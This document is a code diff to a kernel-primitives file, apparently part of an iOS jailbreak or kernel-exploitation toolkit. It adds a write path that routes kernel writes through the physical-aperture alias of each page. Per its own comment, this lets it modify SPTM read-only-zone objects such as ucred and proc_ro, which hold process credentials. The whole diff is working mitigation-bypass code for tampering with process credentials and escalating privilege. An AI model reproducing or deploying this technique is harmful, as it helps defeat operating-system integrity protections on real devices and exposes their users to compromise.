@@ -10,6 +10,48 @@
 
 struct kernel_primitives gPrimitives = { 0 };
 
+// When the kernel R/W primitive is a direct virtual-address read/write (Terminus),
+// SPTM RO-zone objects such as ucred/proc_ro can still be written through their
+// physical-aperture alias. XNU's own pmap_ro_zone_memcpy() uses that same alias.
+static bool gUsePaptWrites = false;
+
+void primitives_set_papt_writes(bool enabled)
+{
+	gUsePaptWrites = enabled;
+	termdiag("primitives_set_papt_writes enabled=%d kread=%p kwrite=%p physwrite=%p phystokv=%p vtophys=%p",
+		enabled, (void *)gPrimitives.kreadbuf, (void *)gPrimitives.kwritebuf,
+		(void *)gPrimitives.physwritebuf, (void *)gPrimitives.phystokv, (void *)gPrimitives.vtophys);
+}
+
+bool primitives_uses_papt_writes(void)
+{
+	return gUsePaptWrites;
+}
+
+static int _kwritebuf_papt(uint64_t kaddr, const void *input, size_t size)
+{
+	static int logCount = 0;
+	__block int pr = 0;
+	enumerate_pages(kaddr, size, vm_real_kernel_page_size, ^bool(uint64_t curKaddr, size_t curSize){
+		uint64_t pa = kvtophys(curKaddr);
+		uint64_t alias = pa ? phystokv(pa) : 0;
+		if (logCount++ < 80) {
+			termdiag("papt_write va=%#llx size=%zu pa=%#llx alias=%#llx direct_kwrite=%p",
+				curKaddr, curSize, pa, alias, (void *)gPrimitives.kwritebuf);
+		}
+		if (alias != 0) {
+			pr = gPrimitives.kwritebuf(alias, input + (curKaddr - kaddr), curSize);
+		}
+		else {
+			// Fall back to the primitive's normal virtual write if this address
+			// cannot be translated through the kernel page tables.
+			pr = gPrimitives.kwritebuf(curKaddr, input + (curKaddr - kaddr), curSize);
+		}
+		return pr == 0;
+	});
+	return pr;
+}
+
 // Wrappers physical <-> virtual
 
 void enumerate_pages(uint64_t start, size_t size, uint64_t pageSize, bool (^block)(uint64_t curStart, size_t curSize))
@@ -122,6 +164,9 @@ int kreadbuf(uint64_t kaddr, void* output, size_t size)
 int kwritebuf(uint64_t kaddr, const void* input, size_t size)
 {
 	if (gPrimitives.kwritebuf) {
+		if (gUsePaptWrites && gPrimitives.vtophys && gPrimitives.phystokv) {
+			return _kwritebuf_papt(kaddr, input, size);
+		}
 		return gPrimitives.kwritebuf(kaddr, input, size);
 	}
 	else if (gPrimitives.physwritebuf && gPrimitives.vtophys) {
